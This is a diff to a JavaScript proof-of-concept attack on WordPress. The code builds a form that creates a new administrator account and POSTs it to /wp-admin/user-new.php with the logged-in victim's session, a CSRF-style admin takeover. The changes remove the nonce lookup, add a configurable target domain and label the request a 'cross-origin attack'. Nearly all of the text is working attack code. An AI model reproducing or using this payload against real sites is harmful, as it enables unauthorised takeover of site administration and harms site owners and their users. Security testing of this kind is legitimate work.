@@ -11,6 +11,11 @@
     
     // Wait a bit to ensure DOM is ready
     setTimeout(function() {
+        // Get target WordPress domain (where admin is logged in)
+        // In real attack, this would be hardcoded target
+        // var targetDomain = prompt('Enter target WordPress domain (e.g., https://target-site.com):') || 'http://localhost';
+        var targetDomain = window.location.origin;
+        
         // Simulate attack - try to add new admin user
         var formData = new FormData();
         formData.append('action', 'createuser');
@@ -23,19 +28,10 @@
         formData.append('role', 'administrator');
         formData.append('send_user_notification', '1');
         
-        // Try to get WordPress nonce (if available)
-        var nonceElement = document.querySelector('input[name="_wpnonce_create-user"]');
-        if (nonceElement) {
-            formData.append('_wpnonce_create-user', nonceElement.value);
-            console.log('📋 WordPress nonce found and added');
-        } else {
-            console.log('❌ No WordPress nonce found - attack may fail');
-        }
+        // Execute cross-origin attack
+        console.log('🎯 Executing CROSS-ORIGIN attack to:', targetDomain);
         
-        // Execute the attack
-        console.log('🎯 Executing attack - POST to /wp-admin/user-new.php');
-        
-        fetch('/wp-admin/user-new.php', {
+        fetch(targetDomain + '/wp-admin/user-new.php', {
             method: 'POST',
             body: formData,
             credentials: 'same-origin'
